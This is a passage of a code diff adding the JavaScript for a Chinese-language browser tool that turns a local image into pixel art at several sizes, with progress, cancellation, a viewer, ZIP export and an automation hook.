+      li.textContent = '还没有目标尺寸。在上方输入数字（如 16、32、64）后点击「添加尺寸」，或直接点击常用尺寸。';
+      sizeList.appendChild(li);
+      return;
+    }
+    state.sizes.forEach(function (n, i) {
+      var li = document.createElement('li');
+      li.className = 'size-chip';
+      li.dataset.size = String(n);
+      var idx = document.createElement('span');
+      idx.className = 'chip-index';
+      idx.textContent = String(i + 1);
+      var val = document.createElement('span');
+      val.className = 'chip-value';
+      val.textContent = n + 'px';
+      var rm = document.createElement('button');
+      rm.type = 'button';
+      rm.className = 'chip-remove';
+      rm.dataset.remove = String(n);
+      rm.setAttribute('aria-label', '删除尺寸 ' + n);
+      rm.title = '删除尺寸 ' + n;
+      rm.textContent = '×';
+      li.appendChild(idx);
+      li.appendChild(val);
+      li.appendChild(rm);
+      sizeList.appendChild(li);
+    });
+    runSummary.textContent = state.sizes.length
+      ? ('共 ' + state.sizes.length + ' 个尺寸，按添加顺序处理')
+      : '';
+  }
+
+  // ---------- 渲染：结果卡片 ----------
+  function thumbDisplayWidth(r) {
+    var k = Math.max(1, Math.floor(Math.min(260 / r.w, 210 / r.h)));
+    return r.w * k;
+  }
+
+  function createResultCard(r) {
+    var card = document.createElement('article');
+    card.className = 'result-card';
+    card.dataset.size = String(r.size);
+    card.dataset.file = r.fileName;
+    card.dataset.width = String(r.w);
+    card.dataset.height = String(r.h);
+
+    var thumbBtn = document.createElement('button');
+    thumbBtn.type = 'button';
+    thumbBtn.className = 'thumb-btn';
+    thumbBtn.dataset.view = String(r.size);
+    thumbBtn.setAttribute('aria-label', '查看 ' + r.size + 'px 结果大图');
+    var img = document.createElement('img');
+    img.className = 'result-thumb';
+    img.src = r.dataUrl;
+    img.alt = '尺寸 ' + r.size + ' 的像素图预览（' + r.w + '×' + r.h + '）';
+    img.width = r.w;
+    img.height = r.h;
+    img.style.width = thumbDisplayWidth(r) + 'px';
+    thumbBtn.appendChild(img);
+
+    var meta = document.createElement('div');
+    meta.className = 'result-meta';
+    var title = document.createElement('div');
+    title.className = 'result-title';
+    var t1 = document.createElement('span');
+    t1.textContent = r.size + 'px';
+    var dim = document.createElement('span');
+    dim.className = 'dim';
+    dim.textContent = r.w + '×' + r.h;
+    title.appendChild(t1); title.appendChild(dim);
+
+    var file = document.createElement('div');
+    file.className = 'result-file';
+    file.textContent = r.fileName;
+
+    var actions = document.createElement('div');
+    actions.className = 'result-actions';
+    var viewBtn = document.createElement('button');
+    viewBtn.type = 'button';
+    viewBtn.className = 'btn btn-ghost btn-small';
+    viewBtn.dataset.view = String(r.size);
+    viewBtn.textContent = '查看大图';
+    var dlBtn = document.createElement('button');
+    dlBtn.type = 'button';
+    dlBtn.className = 'btn btn-ghost btn-small';
+    dlBtn.dataset.download = String(r.size);
+    dlBtn.textContent = '下载 PNG';
+    actions.appendChild(viewBtn);
+    actions.appendChild(dlBtn);
+
+    meta.appendChild(title);
+    meta.appendChild(file);
+    meta.appendChild(actions);
+    card.appendChild(thumbBtn);
+    card.appendChild(meta);
+    return card;
+  }
+
+  function updateResultCard(card, r) {
+    card.dataset.file = r.fileName;
+    card.dataset.width = String(r.w);
+    card.dataset.height = String(r.h);
+    var img = card.querySelector('img.result-thumb');
+    if (img && img.getAttribute('src') !== r.dataUrl) img.src = r.dataUrl;
+    if (img) {
+      img.width = r.w;
+      img.height = r.h;
+      img.alt = '尺寸 ' + r.size + ' 的像素图预览（' + r.w + '×' + r.h + '）';
+      img.style.width = thumbDisplayWidth(r) + 'px';
+    }
+    var dim = card.querySelector('.result-title .dim');
+    if (dim) dim.textContent = r.w + '×' + r.h;
+    var fileEl = card.querySelector('.result-file');
+    if (fileEl) fileEl.textContent = r.fileName;
+  }
+
+  // 增量对账：卡片按 size 复用节点，DOM 顺序严格跟随 state.sizes；
+  // 每完成一个尺寸只插入/更新对应卡片，不重建其它缩略图（减少解码与内存抖动）。
+  function renderResults() {
+    var list = visibleResults();
+    var liveSizes = {};
+
+    list.forEach(function (r) {
+      liveSizes[r.size] = true;
+      var card = cardElements.get(r.size);
+      if (!card) {
+        card = createResultCard(r);
+        cardElements.set(r.size, card);
+      } else {
+        updateResultCard(card, r);
+      }
+    });
+
+    cardElements.forEach(function (card, size) {
+      if (!liveSizes[size]) {
+        card.remove();
+        cardElements.delete(size);
+      }
+    });
+
+    // 按添加顺序归位（稳定移动已有节点，不重建）
+    list.forEach(function (r, i) {
+      var card = cardElements.get(r.size);
+      var nextCard = list[i + 1] ? cardElements.get(list[i + 1].size) : null;
+      if (nextCard) {
+        if (card.nextElementSibling !== nextCard) resultGrid.insertBefore(card, nextCard);
+      } else if (resultGrid.lastElementChild !== card) {
+        resultGrid.appendChild(card);
+      }
+    });
+
+    emptyResults.hidden = list.length > 0;
+    exportCount.hidden = list.length === 0;
+    exportCount.textContent = String(list.length);
+    exportBtn.disabled = list.length === 0;
+  }
+
+  function refreshControls() {
+    var hasImage = !!state.image;
+    var hasSizes = state.sizes.length > 0;
+    processBtn.disabled = !hasImage || !hasSizes || state.running === true || state.loading === true;
+    cancelBtn.hidden = state.running !== true;
+    cancelBtn.disabled = false;
+    exportBtn.disabled = visibleResults().length === 0;
+  }
+
+  // ---------- 查看器 ----------
+  function openViewer(size) {
+    viewerList = visibleResults();
+    var pos = -1;
+    for (var i = 0; i < viewerList.length; i++) if (viewerList[i].size === size) { pos = i; break; }
+    if (pos < 0) return;
+    viewerPos = pos;
+    renderViewer();
+    viewer.hidden = false;
+    viewer.classList.add('open');
+    document.body.style.overflow = 'hidden';
+    viewerClose.focus();
+  }
+
+  function renderViewer() {
+    var r = viewerList[viewerPos];
+    if (!r) { closeViewer(); return; }
+    viewerImg.src = r.dataUrl;
+    viewerImg.alt = r.size + 'px 像素图（' + r.w + '×' + r.h + '）';
+    var maxW = Math.min(1000, window.innerWidth * 0.84);
+    var maxH = window.innerHeight * 0.62;
+    var k = Math.max(1, Math.floor(Math.min(maxW / r.w, maxH / r.h)));
+    viewerImg.style.width = (r.w * k) + 'px';
+    viewerImg.style.height = 'auto';
+    viewerTitle.textContent = r.size + 'px 像素图';
+    viewerMeta.textContent = '输出 ' + r.w + '×' + r.h + ' · ' + r.fileName;
+    viewerIndex.textContent = (viewerPos + 1) + ' / ' + viewerList.length;
+    viewerDownload.dataset.size = String(r.size);
+  }
+
+  function closeViewer() {
+    viewer.classList.remove('open');
+    viewer.hidden = true;
+    document.body.style.overflow = '';
+    // 仅移除 src 属性（不要赋空字符串：那会被解析为当前页面 URL）
+    viewerImg.removeAttribute('src');
+  }
+
+  function stepViewer(delta) {
+    if (!viewerList.length) return;
+    viewerPos = (viewerPos + delta + viewerList.length) % viewerList.length;
+    renderViewer();
+  }
+
+  // ---------- 任务生命周期 ----------
+  // 作废当前任务：标记 token 失效并递增 epoch；旧循环在下一个检查点退出，
+  // 且其发布前的 alive 守卫保证旧结果永远不会进入 state.results / DOM。
+  function supersedeRun() {
+    if (runToken) runToken.cancelled = true;
+    runEpoch++;
+    runToken = null;
+    state.running = false;
+    cancelBtn.hidden = true;
+    cancelBtn.disabled = false;
+    refreshControls();
+  }
+
+  function requestCancel() {
+    if (!runToken) return;
+    runToken.cancelled = true;
+    cancelBtn.disabled = true;
+    progressText.textContent = '正在取消…';
+    setStatus('正在取消任务，已完成的尺寸会保留，未完成的不会留下半成品…', 'warn');
+  }
+
+  function clearResultsForCurrentImage() {
+    state.results.clear();
+    cardElements.clear();
+    resultGrid.innerHTML = '';
+    emptyResults.hidden = false;
+    exportCount.hidden = true;
+    exportCount.textContent = '0';
+    exportBtn.disabled = true;
+    closeViewer();
+  }
+
+  function addSize(raw) {
+    var n = parseSize(raw);
+    if (n === null) {
+      setSizeHint('请输入 1–' + MAX_SIZE + ' 之间的整数尺寸（像素宽度）。', 'error');
+      sizeInput.focus();
+      return false;
+    }
+    if (state.sizes.indexOf(n) !== -1) {
+      setSizeHint('尺寸 ' + n + ' 已在列表中，重复尺寸只保留一个。', 'warn');
+      sizeInput.value = '';
+      return true;
+    }
+    // 增删尺寸时若有任务在跑，旧任务必须立即终止
+    if (state.running) {
+      supersedeRun();
+      progressWrap.dataset.state = 'canceled';
+      setProgress(0);
+      progressText.textContent = '尺寸列表已变更，旧任务已终止';
+      setStatus('目标尺寸发生变化，旧任务已终止；请按新的尺寸列表重新开始处理。', 'warn');
+    }
+    state.sizes.push(n);
+    sizeInput.value = '';
+    setSizeHint('已添加尺寸 ' + n + '（第 ' + state.sizes.length + ' 个）。', 'ok');
+    renderSizeList();
+    refreshControls();
+    return true;
+  }
+
+  function removeSize(n) {
+    var i = state.sizes.indexOf(n);
+    if (i === -1) return;
+    if (state.running) {
+      supersedeRun();
+      progressWrap.dataset.state = 'canceled';
+      setProgress(0);
+      progressText.textContent = '尺寸列表已变更，旧任务已终止';
+      setStatus('已删除尺寸 ' + n + '，运行中的旧任务已终止。', 'warn');
+    }
+    state.sizes.splice(i, 1);
+    state.results.delete(n);
+    if (!viewer.hidden) closeViewer();
+    renderSizeList();
+    renderResults();
+    refreshControls();
+    setSizeHint('已删除尺寸 ' + n + '。', '');
+  }
+
+  function loadImageFile(file) {
+    if (!file) return;
+    var isImage = /^image\//.test(file.type) || /\.(png|jpe?g|gif|webp|bmp|avif|ico)$/i.test(file.name || '');
+    if (!isImage) {
+      setStatus('请选择图片文件（PNG / JPG / WebP / GIF / BMP 等）。', 'error');
+      return;
+    }
+
+    // 1) 立即进入加载态并终止旧任务、清空旧图结果（同步完成，杜绝旧缩略图残留）
+    state.loading = true;
+    supersedeRun();
+    clearResultsForCurrentImage();
+    progressWrap.classList.remove('visible');
+    progressWrap.dataset.state = 'idle';
+    setProgress(0);
+    progressText.textContent = '准备中…';
+    setStatus('正在读取图片「' + file.name + '」…', 'info');
+    refreshControls();
+
+    var previousUrl = state.image ? state.image.url : null;
+    var url = URL.createObjectURL(file);
+    var img = new Image();
+    var released = false;
+    function releaseDecodeImage() {
+      if (released) return;
+      released = true;
+      img.onload = null;
+      img.onerror = null;
+      // 用 1px 数据图替换，释放解码位图；不要赋空串（会被解析为页面 URL 并产生请求）
+      img.src = 'data:image/gif;base64,R0lGODlhAQABAAAAACw=';
+    }
+
+    img.onload = function () {
+      try {
+        var w = img.naturalWidth || img.width;
+        var h = img.naturalHeight || img.height;
+        if (!w || !h) throw new Error('图片分辨率为 0');
+
+        var canvas = document.createElement('canvas');
+        canvas.width = w;
+        canvas.height = h;
+        var ctx = canvas.getContext('2d', { willReadFrequently: true });
+        ctx.drawImage(img, 0, 0);
+        var imageData = ctx.getImageData(0, 0, w, h);
+        var pixels = imageData.data;
+
+        // 全透明像素的 RGB 归一化为 0，避免任何编码器/统计路径带出杂色；
+        // alpha=0 本身保证它们在预览与导出中完全透明。
+        for (var i = 0; i < pixels.length; i += 4) {
+          if (pixels[i + 3] === 0) { pixels[i] = 0; pixels[i + 1] = 0; pixels[i + 2] = 0; }
+        }
+
+        // 2) 提交前再次作废：若解码窗口内有针对旧图启动的任务（正常已被 loading 拦截），
+        //    其代际守卫与下方清空保证旧结果不可能落到新图列表。
+        supersedeRun();
+        clearResultsForCurrentImage();
+        progressWrap.classList.remove('visible');
+        progressWrap.dataset.state = 'idle';
+        setProgress(0);
+
+        // 3) 提交新原图状态（此刻起所有新任务只可能读到新图）
+        state.image = { name: file.name, width: w, height: h, pixels: pixels, url: url };
+        state.loading = false;
+        if (previousUrl) { try { URL.revokeObjectURL(previousUrl); } catch (e) {} }
+
+        originalPrev.src = url;
+        originalPrev.alt = '原图预览：' + file.name + '（' + w + '×' + h + '）';
+        originalPrev.hidden = false;
+        dropEmpty.style.display = 'none';
+        dropZone.classList.add('has-image');
+
+        fileInfo.innerHTML = '<b>' + escapeHtml(file.name) + '</b><br>' +
+          '<span class="dim">' + w + ' × ' + h + ' px</span> · ' + formatBytes(file.size);
+
+        setStatus('已载入原图 ' + w + '×' + h + '。确认/添加目标尺寸后点击「开始处理」。', 'success');
+        refreshControls();
+      } catch (err) {
+        state.loading = false;
+        URL.revokeObjectURL(url);
+        setStatus('图片读取或解码失败：' + (err && err.message ? err.message : err) + '，请换一张图片。', 'error');
+        refreshControls();
+      } finally {
+        releaseDecodeImage();
+      }
+    };
+
+    img.onerror = function () {
+      state.loading = false;
+      URL.revokeObjectURL(url);
+      setStatus('图片「' + file.name + '」无法在浏览器中解码，请更换为 PNG / JPG / WebP 等格式。', 'error');
+      refreshControls();
+      releaseDecodeImage();
+    };
+
+    img.src = url;
+  }
+
+  async function startRun() {
+    if (state.running) return;
+    if (state.loading) { setStatus('新图片仍在读取，请稍候再开始处理。', 'warn'); return; }
+    if (!state.image) { setStatus('请先选择一张本地图片。', 'warn'); pickBtn.focus(); return; }
+    if (state.sizes.length === 0) { setStatus('请先添加至少一个目标尺寸。', 'warn'); sizeInput.focus(); return; }
+
+    var epoch = ++runEpoch;
+    var token = { epoch: epoch, cancelled: false };
+    runToken = token;
+    state.running = true;
+
+    progressWrap.classList.add('visible');
+    progressWrap.dataset.state = 'running';
+    setProgress(0);
+    progressText.textContent = '准备开始…';
+    setStatus('正在批量生成像素图，可随时点击「取消处理」。', 'info');
+    refreshControls();
+    await yieldToUI(); // 让运行态与取消按钮先绘制
+
+    var plan = state.sizes.slice(); // 本轮快照：运行中尺寸列表若变更会直接作废本轮
+    var completed = 0;
+    try {
+      for (var i = 0; i < plan.length; i++) {
+        if (!alive(token)) throw CANCELLED;
+        var size = plan[i];
+        var dims = resolveDims(state.image.width, state.image.height, size);
+
+        progressText.textContent = '正在生成 ' + (i + 1) + '/' + plan.length + '：' + size + 'px（输出 ' + dims.w + '×' + dims.h + '）';
+        setProgress(i / plan.length);
+
+        var pixels = await sampleSize(
+          { width: state.image.width, height: state.image.height, pixels: state.image.pixels },
+          dims, token,
+          function (frac) { setProgress((i + frac) / plan.length); }
+        );
+        if (!alive(token)) throw CANCELLED;
+
+        var dataUrl = encodePng(pixels, dims.w, dims.h);
+        if (!alive(token)) throw CANCELLED; // 编码期间若被取消，绝不发布
+
+        var result = {
+          size: size,
+          w: dims.w,
+          h: dims.h,
+          fileName: 'pixel-' + size + '.png',
+          dataUrl: dataUrl
+        };
+        // 发布前最后一次代际守卫：换图/增删/取消导致的旧轮次一律不得写入
+        if (!alive(token)) throw CANCELLED;
+        state.results.set(size, result);
+        completed++;
+        renderResults();
+        setProgress((i + 1) / plan.length);
+        await yieldToUI();
+      }
+
+      // 正常完成
+      if (runToken === token) { runToken = null; state.running = false; }
+      progressWrap.dataset.state = 'done';
+      setProgress(1);
+      progressText.textContent = '全部完成：' + plan.length + ' 个尺寸已生成';
+      setStatus('处理完成，共 ' + completed + ' 张像素图。可点击缩略图逐张查看，或打包下载全部结果。', 'success');
+      refreshControls();
+    } catch (err) {
+      var owned = (runToken === token);
+      if (err === CANCELLED) {
+        if (owned) {
+          runToken = null;
+          state.running = false;
+          progressWrap.dataset.state = 'canceled';
+          progressText.textContent = '已取消：未写入任何半成品结果（已完成 ' + completed + '/' + plan.length + '）';
+          setStatus('任务已取消。列表中仅保留取消前已完整生成的 ' + completed + ' 张结果，导出包也只包含这些文件；可重新点击「开始处理」。', 'warn');
+          renderResults();
+          refreshControls();
+        }
+        // 被换图/尺寸变更取代的旧轮次：界面已由新的操作负责，这里静默退出
+      } else {
+        console.error('[pixel-lab] run failed:', err);
+        if (owned) {
+          runToken = null;
+          state.running = false;
+          progressWrap.dataset.state = 'error';
+          progressText.textContent = '处理失败';
+          setStatus('处理过程中出错：' + (err && err.message ? err.message : String(err)) + '。已完成的结果仍保留。', 'error');
+          renderResults();
+          refreshControls();
+        }
+      }
+    }
+  }
+
+  async function exportAll() {
+    var files = visibleResults().map(function (r) {
+      return { name: r.fileName, bytes: dataUrlToBytes(r.dataUrl) };
+    });
+    if (files.length === 0) {
+      setStatus('还没有可导出的结果，请先选择图片并生成像素图。', 'warn');
+      return;
+    }
+    var originalHtml = exportBtn.innerHTML;
+    exportBtn.disabled = true;
+    exportBtn.textContent = '正在打包 ' + files.length + ' 个文件…';
+    try {
+      // 按当前尺寸顺序构建；文件名与尺寸一一对应
+      var zip = buildZip(files);
+      downloadBlob(zip, 'pixel-art-results.zip');
+      var names = files.map(function (f) { return f.name; }).join('、');
+      setStatus('已打包导出 ' + files.length + ' 个 PNG（' + names + '）。ZIP 内文件与页面预览完全一致。', 'success');
+    } catch (err) {
+      console.error('[pixel-lab] export failed:', err);
+      setStatus('打包导出失败：' + (err && err.message ? err.message : String(err)), 'error');
+    } finally {
+      exportBtn.innerHTML = originalHtml;
+      refreshControls();
+    }
+  }
+
+  // ---------- 事件绑定 ----------
+  pickBtn.addEventListener('click', function () { fileInput.click(); });
+  dropZone.addEventListener('click', function (e) {
+    if (e.target.closest('button')) return;
+    if (dropZone.classList.contains('has-image') && e.target === originalPrev) return;
+    fileInput.click();
+  });
+  dropZone.addEventListener('keydown', function (e) {
+    if (e.key === 'Enter' || e.key === ' ') { e.preventDefault(); fileInput.click(); }
+  });
+  fileInput.addEventListener('change', function () {
+    var f = fileInput.files && fileInput.files[0];
+    if (f) loadImageFile(f);
+    fileInput.value = ''; // 允许再次选择同一个文件
+  });
+
+  var dragDepth = 0;
+  ['dragenter', 'dragover'].forEach(function (ev) {
+    dropZone.addEventListener(ev, function (e) {
+      e.preventDefault();
+      if (ev === 'dragenter') dragDepth++;
+      dropZone.classList.add('dragover');
+    });
+  });
+  ['dragleave', 'drop'].forEach(function (ev) {
+    dropZone.addEventListener(ev, function (e) {
+      e.preventDefault();
+      if (ev === 'dragleave') { dragDepth = Math.max(0, dragDepth - 1); if (dragDepth > 0) return; }
+      dragDepth = 0;
+      dropZone.classList.remove('dragover');
+      if (ev === 'drop') {
+        var f = e.dataTransfer && e.dataTransfer.files && e.dataTransfer.files[0];
+        if (f) loadImageFile(f);
+      }
+    });
+  });
+  // 阻止浏览器在拖到窗口外时直接打开图片
+  window.addEventListener('dragover', function (e) { e.preventDefault(); });
+  window.addEventListener('drop', function (e) { e.preventDefault(); });
+
+  // 剪贴板粘贴图片
+  document.addEventListener('paste', function (e) {
+    var items = e.clipboardData && e.clipboardData.items;
+    if (!items) return;
+    for (var i = 0; i < items.length; i++) {
+      if (items[i].kind === 'file' && /^image\//.test(items[i].type || '')) {
+        var f = items[i].getAsFile();
+        if (f) { loadImageFile(f); break; }
+      }
+    }
+  });
+
+  sizeForm.addEventListener('submit', function (e) {
+    e.preventDefault();
+    addSize(sizeInput.value);
+  });
+  presetRow.addEventListener('click', function (e) {
+    var btn = e.target.closest('[data-preset]');
+    if (btn) addSize(btn.dataset.preset);
+  });
+  sizeList.addEventListener('click', function (e) {
+    var btn = e.target.closest('[data-remove]');
+    if (btn) removeSize(parseInt(btn.dataset.remove, 10));
+  });
+
+  processBtn.addEventListener('click', function () { startRun(); });
+  cancelBtn.addEventListener('click', function () { requestCancel(); });
+  exportBtn.addEventListener('click', function () { exportAll(); });
+
+  resultGrid.addEventListener('click', function (e) {
+    var viewEl = e.target.closest('[data-view]');
+    if (viewEl) { openViewer(parseInt(viewEl.dataset.view, 10)); return; }
+    var dlEl = e.target.closest('[data-download]');
+    if (dlEl) {
+      var r = state.results.get(parseInt(dlEl.dataset.download, 10));
+      if (r) downloadDataUrl(r.dataUrl, r.fileName);
+    }
+  });
+
+  viewerClose.addEventListener('click', closeViewer);
+  viewerPrev.addEventListener('click', function () { stepViewer(-1); });
+  viewerNext.addEventListener('click', function () { stepViewer(1); });
+  viewerDownload.addEventListener('click', function () {
+    var size = parseInt(viewerDownload.dataset.size, 10);
+    var r = state.results.get(size);
+    if (r) downloadDataUrl(r.dataUrl, r.fileName);
+  });
+  viewer.addEventListener('click', function (e) { if (e.target === viewer) closeViewer(); });
+  document.addEventListener('keydown', function (e) {
+    if (viewer.hidden) return;
+    if (e.key === 'Escape') { closeViewer(); }
+    else if (e.key === 'ArrowLeft') { e.preventDefault(); stepViewer(-1); }
+    else if (e.key === 'ArrowRight') { e.preventDefault(); stepViewer(1); }
+  });
+  window.addEventListener('resize', function () {
+    if (!viewer.hidden) renderViewer();
+  });
+  window.addEventListener('beforeunload', function () {
+    if (state.image && state.image.url) { try { URL.revokeObjectURL(state.image.url); } catch (e) {} }
+  });
+
+  // ---------- 可编程钩子（供本机终端探测脚本 / 自动化校验使用） ----------
+  window.__pixelLab = {
+    version: '1.0.0',
+    getState: function () {
+      return {
+        hasImage: !!state.image,
+        loading: state.loading === true,
+        sourceName: state.image ? state.image.name : null,
+        sourceWidth: state.image ? state.image.width : 0,
+        sourceHeight: state.image ? state.image.height : 0,
+        sizes: state.sizes.slice(),
+        running: state.running === true,
+        progress: Number(progressBar.getAttribute('aria-valuenow') || '0'),
+        status: statusText.textContent,
+        results: visibleResults().map(function (r) {
+          return { size: r.size, width: r.w, height: r.h, fileName: r.fileName, dataUrl: r.dataUrl };
+        })
+      };
+    },
+    addSize: function (n) { addSize(String(n)); return state.sizes.slice(); },
+    removeSize: function (n) { removeSize(Number(n)); return state.sizes.slice(); },
+    cancel: function () { requestCancel(); },
+    run: async function () { await startRun(); return this.getState(); },
+    exportZip: function () { return exportAll(); },
+    getZipBase64: async function () {
+      var files = visibleResults().map(function (r) {
+        return { name: r.fileName, bytes: dataUrlToBytes(r.dataUrl) };
+      });
+      if (!files.length) return null;
+      return await blobToBase64(buildZip(files));
+    },
+    loadImageFromUrl: async function (url, name) {
+      var resp = await fetch(url);
+      if (!resp.ok) throw new Error('fetch image failed: ' + resp.status);
+      var blob = await resp.blob();
+      var file = new File([blob], name || 'api-image.png', { type: blob.type || 'image/png' });
+      loadImageFile(file);
+      // 等待解码与提交完成
+      for (var i = 0; i < 100; i++) {
+        await yieldToUI();
+        if (state.image && state.image.name === file.name) break;
+      }
+      return this.getState();
+    }
+  };
+
+  // ---------- 初始化 ----------
+  renderSizeList();
+  renderResults();
+  refreshControls();
+  setProgress(0);
+})();
+</script>
 </body>
 </html>
